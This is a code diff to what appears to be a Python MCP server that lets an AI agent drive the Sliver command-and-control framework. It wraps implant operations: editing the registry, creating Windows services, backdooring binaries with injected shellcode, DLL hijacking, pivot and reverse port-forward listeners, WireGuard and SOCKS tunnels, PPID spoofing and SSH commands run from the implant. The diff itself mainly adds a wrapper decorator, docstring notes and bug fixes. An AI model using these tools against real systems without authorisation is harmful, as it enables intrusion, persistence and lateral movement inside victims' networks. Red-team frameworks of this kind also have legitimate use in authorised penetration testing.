 async def implant_screenshot(implant_id: str, implant_type: str = "session") -> str:
     """Take a screenshot on the implant's host. Returns base64-encoded PNG.
 
@@ -1586,11 +1792,12 @@ async def implant_screenshot(implant_id: str, implant_type: str = "session") -> 
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_registry_read(
     implant_id: str, hive: str, reg_path: str, key: str,
     hostname: str = "", implant_type: str = "session",
 ) -> str:
-    """Read a value from the Windows registry.
+    """Read a value from the Windows registry (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1606,6 +1813,7 @@ async def implant_registry_read(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_registry_write(
     implant_id: str, hive: str, reg_path: str, key: str,
     string_value: str = "", byte_value_b64: str = "",
@@ -1613,7 +1821,7 @@ async def implant_registry_write(
     reg_type: int = 1, hostname: str = "",
     implant_type: str = "session",
 ) -> str:
-    """Write a value to the Windows registry.
+    """Write a value to the Windows registry (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1639,11 +1847,12 @@ async def implant_registry_write(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_registry_create_key(
     implant_id: str, hive: str, reg_path: str, key: str,
     hostname: str = "", implant_type: str = "session",
 ) -> str:
-    """Create a registry key on the Windows implant.
+    """Create a registry key (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1661,11 +1870,12 @@ async def implant_registry_create_key(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_registry_delete_key(
     implant_id: str, hive: str, reg_path: str, key: str,
     hostname: str = "", implant_type: str = "session",
 ) -> str:
-    """Delete a registry key (Windows only, uses raw gRPC stub).
+    """Delete a registry key (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1684,11 +1894,12 @@ async def implant_registry_delete_key(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_registry_list_subkeys(
     implant_id: str, hive: str, reg_path: str,
     hostname: str = "", implant_type: str = "session",
 ) -> str:
-    """List registry subkeys (Windows only).
+    """List registry subkeys (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1706,11 +1917,12 @@ async def implant_registry_list_subkeys(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_registry_list_values(
     implant_id: str, hive: str, reg_path: str,
     hostname: str = "", implant_type: str = "session",
 ) -> str:
-    """List registry values under a key (Windows only).
+    """List registry values under a key (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1732,14 +1944,16 @@ async def implant_registry_list_values(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def session_start_service(
     session_id: str, name: str, description: str,
     exe: str, hostname: str = "", arguments: str = "",
 ) -> str:
-    """Create and start a Windows service (session-only).
+    """Create and start a Windows service (Windows only, session-only — no beacon support).
+    Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
-        session_id: The session ID.
+        session_id: The session ID (not beacon ID).
         name: Service name.
         description: Service description.
         exe: Path to service executable.
@@ -1755,13 +1969,15 @@ async def session_start_service(
 
 
 @mcp.tool()
+@_safe_tool
 async def session_stop_service(
     session_id: str, name: str, hostname: str = ""
 ) -> str:
-    """Stop a Windows service (session-only).
+    """Stop a Windows service (Windows only, session-only — no beacon support).
+    Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
-        session_id: The session ID.
+        session_id: The session ID (not beacon ID).
         name: Service name.
         hostname: Target hostname.
     """
@@ -1771,13 +1987,15 @@ async def session_stop_service(
 
 
 @mcp.tool()
+@_safe_tool
 async def session_remove_service(
     session_id: str, name: str, hostname: str = ""
 ) -> str:
-    """Remove a Windows service (session-only).
+    """Remove a Windows service (Windows only, session-only — no beacon support).
+    Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
-        session_id: The session ID.
+        session_id: The session ID (not beacon ID).
         name: Service name.
         hostname: Target hostname.
     """
@@ -1787,13 +2005,14 @@ async def session_remove_service(
 
 
 @mcp.tool()
+@_safe_tool
 async def session_backdoor(
     session_id: str, remote_path: str, profile_name: str
 ) -> str:
-    """Backdoor a binary on the implant's host by injecting Sliver shellcode (session-only).
+    """Backdoor a binary on the implant's host by injecting Sliver shellcode (session-only — no beacon support).
 
     Args:
-        session_id: The session ID.
+        session_id: The session ID (not beacon ID).
         remote_path: Path to the binary to backdoor.
         profile_name: Implant profile name to inject.
     """
@@ -1803,11 +2022,12 @@ async def session_backdoor(
 
 
 @mcp.tool()
+@_safe_tool
 async def session_pivot_listeners(session_id: str) -> str:
-    """List pivot listeners on a session.
+    """List pivot listeners on a session (session-only — no beacon support).
 
     Args:
-        session_id: The session ID.
+        session_id: The session ID (not beacon ID).
     """
     session = await _interact_session(session_id)
     result = await session.pivot_listeners()
@@ -1819,6 +2039,7 @@ async def session_pivot_listeners(session_id: str) -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def pivot_graph() -> str:
     """Get the pivot graph showing all pivot connections between implants."""
     client = await _get_client()
@@ -1827,20 +2048,23 @@ async def pivot_graph() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def start_pivot_listener(
-    implant_id: str, pivot_type: int = 0, bind_address: str = "0.0.0.0:9898",
+    implant_id: str, pivot_type: int | str = 0, bind_address: str = "0.0.0.0:9898",
     implant_type: str = "session",
 ) -> str:
     """Start a pivot listener on an implant.
 
     Args:
         implant_id: Session or beacon ID.
-        pivot_type: Pivot protocol type (0=TCP, 1=UDP).
+        pivot_type: Pivot protocol — 0/'tcp', 1/'udp', 2/'namedpipe'.
         bind_address: Address and port to listen on.
         implant_type: 'session' or 'beacon'.
     """
     interactive = await _interact(implant_id, implant_type)
-    parts = bind_address.rsplit(":", 1)
+    type_map = {"tcp": 0, "udp": 1, "namedpipe": 2}
+    if isinstance(pivot_type, str):
+        pivot_type = type_map.get(pivot_type.lower(), 0)
     req = sliver_pb2.PivotStartListenerReq(Type=pivot_type, BindAddress=bind_address)
     result = await interactive._stub.PivotStartListener(
         interactive._request(req), timeout=interactive.timeout
@@ -1849,6 +2073,7 @@ async def start_pivot_listener(
 
 
 @mcp.tool()
+@_safe_tool
 async def stop_pivot_listener(
     implant_id: str, pivot_id: int, implant_type: str = "session"
 ) -> str:
@@ -1872,6 +2097,7 @@ async def stop_pivot_listener(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def start_rport_fwd_listener(
     implant_id: str, bind_address: str, forward_address: str,
     forward_port: int, bind_port: int,
@@ -1881,16 +2107,20 @@ async def start_rport_fwd_listener(
 
     Args:
         implant_id: Session or beacon ID.
-        bind_address: Address to bind on the implant.
-        forward_address: Address to forward traffic to.
-        forward_port: Port to forward to.
-        bind_port: Port to bind on the implant.
+        bind_address: Bind host (e.g. '127.0.0.1' or '127.0.0.1:8080').
+        forward_address: Forward host (e.g. '10.0.0.1' or '10.0.0.1:80').
+        forward_port: Port to forward to (also appended to forward_address if missing).
+        bind_port: Port to bind on the implant (also appended to bind_address if missing).
         implant_type: 'session' or 'beacon'.
     """
     interactive = await _interact(implant_id, implant_type)
+    if ":" not in bind_address:
+        bind_address = f"{bind_address}:{bind_port}"
+    if ":" not in forward_address:
+        forward_address = f"{forward_address}:{forward_port}"
     req = sliver_pb2.RportFwdStartListenerReq(
-        BindAddress=bind_address, ForwardAddress=forward_address,
-        ForwardPort=forward_port, BindPort=bind_port,
+        BindAddress=bind_address, forwardAddress=forward_address,
+        forwardPort=forward_port, BindPort=bind_port,
     )
     result = await interactive._stub.StartRportFwdListener(
         interactive._request(req), timeout=interactive.timeout
@@ -1899,6 +2129,7 @@ async def start_rport_fwd_listener(
 
 
 @mcp.tool()
+@_safe_tool
 async def list_rport_fwd_listeners(
     implant_id: str, implant_type: str = "session"
 ) -> str:
@@ -1917,6 +2148,7 @@ async def list_rport_fwd_listeners(
 
 
 @mcp.tool()
+@_safe_tool
 async def stop_rport_fwd_listener(
     implant_id: str, listener_id: int, implant_type: str = "session"
 ) -> str:
@@ -1940,11 +2172,12 @@ async def stop_rport_fwd_listener(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def wg_start_port_forward(
     implant_id: str, local_port: int, remote_address: str,
     implant_type: str = "session",
 ) -> str:
-    """Start WireGuard port forwarding on an implant.
+    """Start WireGuard port forwarding on an implant. Requires a WireGuard transport implant; returns UNIMPLEMENTED on non-WG sessions.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1952,6 +2185,7 @@ async def wg_start_port_forward(
         remote_address: Remote address:port to forward to.
         implant_type: 'session' or 'beacon'.
     """
+    await _require_wg(implant_id, implant_type)
     interactive = await _interact(implant_id, implant_type)
     req = sliver_pb2.WGPortForwardStartReq(LocalPort=local_port, RemoteAddress=remote_address)
     result = await interactive._stub.WGStartPortForward(
@@ -1961,16 +2195,18 @@ async def wg_start_port_forward(
 
 
 @mcp.tool()
+@_safe_tool
 async def wg_stop_port_forward(
     implant_id: str, forwarder_id: int, implant_type: str = "session"
 ) -> str:
-    """Stop WireGuard port forwarding.
+    """Stop WireGuard port forwarding. Requires a WireGuard transport implant.
 
     Args:
         implant_id: Session or beacon ID.
         forwarder_id: Forwarder ID.
         implant_type: 'session' or 'beacon'.
     """
+    await _require_wg(implant_id, implant_type)
     interactive = await _interact(implant_id, implant_type)
     req = sliver_pb2.WGPortForwardStopReq(ID=forwarder_id)
     result = await interactive._stub.WGStopPortForward(
@@ -1980,16 +2216,18 @@ async def wg_stop_port_forward(
 
 
 @mcp.tool()
+@_safe_tool
 async def wg_start_socks(
     implant_id: str, port: int, implant_type: str = "session"
 ) -> str:
-    """Start a WireGuard SOCKS proxy.
+    """Start a WireGuard SOCKS proxy. Requires a WireGuard transport implant; returns UNIMPLEMENTED on non-WG sessions.
 
     Args:
         implant_id: Session or beacon ID.
         port: SOCKS proxy port.
         implant_type: 'session' or 'beacon'.
     """
+    await _require_wg(implant_id, implant_type)
     interactive = await _interact(implant_id, implant_type)
     req = sliver_pb2.WGSocksStartReq(Port=port)
     result = await interactive._stub.WGStartSocks(
@@ -1999,16 +2237,18 @@ async def wg_start_socks(
 
 
 @mcp.tool()
+@_safe_tool
 async def wg_stop_socks(
     implant_id: str, socks_id: int, implant_type: str = "session"
 ) -> str:
-    """Stop a WireGuard SOCKS proxy.
+    """Stop a WireGuard SOCKS proxy. Requires a WireGuard transport implant.
 
     Args:
         implant_id: Session or beacon ID.
         socks_id: SOCKS server ID.
         implant_type: 'session' or 'beacon'.
     """
+    await _require_wg(implant_id, implant_type)
     interactive = await _interact(implant_id, implant_type)
     req = sliver_pb2.WGSocksStopReq(ID=socks_id)
     result = await interactive._stub.WGStopSocks(
@@ -2018,15 +2258,17 @@ async def wg_stop_socks(
 
 
 @mcp.tool()
+@_safe_tool
 async def wg_list_forwarders(
     implant_id: str, implant_type: str = "session"
 ) -> str:
-    """List active WireGuard TCP forwarders.
+    """List active WireGuard TCP forwarders. Requires a WireGuard transport implant; returns UNIMPLEMENTED on non-WG sessions.
 
     Args:
         implant_id: Session or beacon ID.
         implant_type: 'session' or 'beacon'.
     """
+    await _require_wg(implant_id, implant_type)
     interactive = await _interact(implant_id, implant_type)
     req = sliver_pb2.WGTCPForwardersReq()
     result = await interactive._stub.WGListForwarders(
@@ -2036,15 +2278,17 @@ async def wg_list_forwarders(
 
 
 @mcp.tool()
+@_safe_tool
 async def wg_list_socks_servers(
     implant_id: str, implant_type: str = "session"
 ) -> str:
-    """List active WireGuard SOCKS servers.
+    """List active WireGuard SOCKS servers. Requires a WireGuard transport implant; returns UNIMPLEMENTED on non-WG sessions.
 
     Args:
         implant_id: Session or beacon ID.
         implant_type: 'session' or 'beacon'.
     """
+    await _require_wg(implant_id, implant_type)
     interactive = await _interact(implant_id, implant_type)
     req = sliver_pb2.WGSocksServersReq()
     result = await interactive._stub.WGListSocksServers(
@@ -2058,6 +2302,7 @@ async def wg_list_socks_servers(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_register_extension(
     implant_id: str, name: str, data_b64: str, os_target: str,
     init_func: str = "", implant_type: str = "session",
@@ -2083,6 +2328,7 @@ async def implant_register_extension(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_call_extension(
     implant_id: str, name: str, export: str, args_b64: str = "",
     implant_type: str = "session",
@@ -2106,6 +2352,7 @@ async def implant_call_extension(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_list_extensions(
     implant_id: str, implant_type: str = "session"
 ) -> str:
@@ -2128,6 +2375,7 @@ async def implant_list_extensions(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_run_ssh_command(
     implant_id: str, hostname: str, port: int, command: str,
     username: str, password: str = "", priv_key_b64: str = "",
@@ -2162,12 +2410,13 @@ async def implant_run_ssh_command(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_hijack_dll(
     implant_id: str, reference_dll_path: str, target_path: str,
     profile_name: str, reference_dll_b64: str = "",
     implant_type: str = "session",
 ) -> str:
-    """DLL hijack attack — plant a malicious DLL (Windows only).
+    """DLL hijack attack — plant a malicious DLL (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -2194,6 +2443,7 @@ async def implant_hijack_dll(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_reconfigure(
     implant_id: str, reconnect_interval: int = 0,
     beacon_interval: int = 0, beacon_jitter: int = 0,
@@ -2225,40 +2475,37 @@ async def implant_reconfigure(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
-async def create_socks_proxy(
-    implant_id: str, port: int, implant_type: str = "session"
-) -> str:
-    """Create a SOCKS5 proxy through the implant.
+@_safe_tool
+async def create_socks_proxy(implant_id: str) -> str:
+    """Create a SOCKS5 proxy tunnel through an active session. Registers the tunnel
+    on the Sliver server. Returns the TunnelID needed to relay traffic via the
+    SocksProxy stream RPC, and to close the tunnel later.
+
+    Note: requires an active session (not beacon). The Sliver server manages the
+    tunnel; use the returned TunnelID with close_socks_proxy to tear it down.
 
     Args:
-        implant_id: Session or beacon ID.
-        port: Local port for the SOCKS proxy.
-        implant_type: 'session' or 'beacon'.
+        implant_id: Session ID (sessions only — beacons not supported for SOCKS).
     """
-    interactive = await _interact(implant_id, implant_type)
-    req = sliver_pb2.Socks(Port=port)
-    result = await interactive._stub.CreateSocks(
-        interactive._request(req) if hasattr(req, 'Request') else req,
-        timeout=interactive.timeout,
-    )
+    interactive = await _interact_session(implant_id)
+    req = sliver_pb2.Socks(SessionID=interactive.session_id)
+    result = await interactive._stub.CreateSocks(req, timeout=interactive.timeout)
     return json.dumps(_pb_to_dict(result), indent=2)
 
 
 @mcp.tool()
-async def close_socks_proxy(
-    implant_id: str, port: int, implant_type: str = "session"
-) -> str:
-    """Close a SOCKS5 proxy.
+@_safe_tool
+async def close_socks_proxy(implant_id: str, tunnel_id: int) -> str:
+    """Close a SOCKS5 proxy tunnel (session-only — no beacon support).
 
     Args:
-        implant_id: Session or beacon ID.
-        port: SOCKS proxy port to close.
-        implant_type: 'session' or 'beacon'.
+        implant_id: Session ID (not beacon ID).
+        tunnel_id: Tunnel ID returned by create_socks_proxy.
     """
-    interactive = await _interact(implant_id, implant_type)
-    req = sliver_pb2.Socks(Port=port)
+    interactive = await _interact_session(implant_id)
+    req = sliver_pb2.Socks(TunnelID=tunnel_id, SessionID=interactive.session_id)
     await interactive._stub.CloseSocks(req, timeout=interactive.timeout)
-    return json.dumps({"status": "closed", "port": port})
+    return json.dumps({"status": "closed", "tunnel_id": tunnel_id})
 
 
 # ═══════════════════════════════════════════════════════════════════════
@@ -2266,26 +2513,28 @@ async def close_socks_proxy(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_execute_windows(
-    implant_id: str, exe: str, args: list[str] | None = None,
-    output: bool = True, hide_window: bool = True, ppi_target: str = "",
+    implant_id: str, exe: str, args: str = "",
+    output: bool = True, use_token: bool = False, ppid: int = 0,
     implant_type: str = "session",
 ) -> str:
-    """Execute a Windows command with extended options (hidden window, PPID spoofing).
+    """Execute a Windows command with extended options (Windows only). Supports token impersonation and PPID spoofing.
+    Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
-        exe: Binary to execute.
-        args: Arguments.
+        exe: Binary path to execute.
+        args: Arguments string.
         output: Capture output.
-        hide_window: Hide the process window.
-        ppi_target: Target process for PPID spoofing.
+        use_token: Use current impersonation token.
+        ppid: Parent PID for PPID spoofing (0 = default).
         implant_type: 'session' or 'beacon'.
     """
     interactive = await _interact(implant_id, implant_type)
     req = sliver_pb2.ExecuteWindowsReq(
-        Path=exe, Args=args or [], Output=output,
-        HideWindow=hide_window, PPid=0,
+        Path=exe, Args=args, Output=output,
+        UseToken=use_token, PPid=ppid,
     )
     result = await interactive._stub.ExecuteWindows(
         interactive._request(req), timeout=interactive.timeout
@@ -2298,6 +2547,7 @@ async def implant_execute_windows(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def open_session_from_beacon(beacon_id: str, delay: int = 0) -> str:
     """Open an interactive session from a beacon. The beacon will spawn an interactive
     session on its next check-in.
@@ -2315,6 +2565,7 @@ async def open_session_from_beacon(beacon_id: str, delay: int = 0) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def close_interactive_session(session_id: str) -> str:
     """Close an interactive session (the implant reverts to beacon mode if it was a beacon).
 
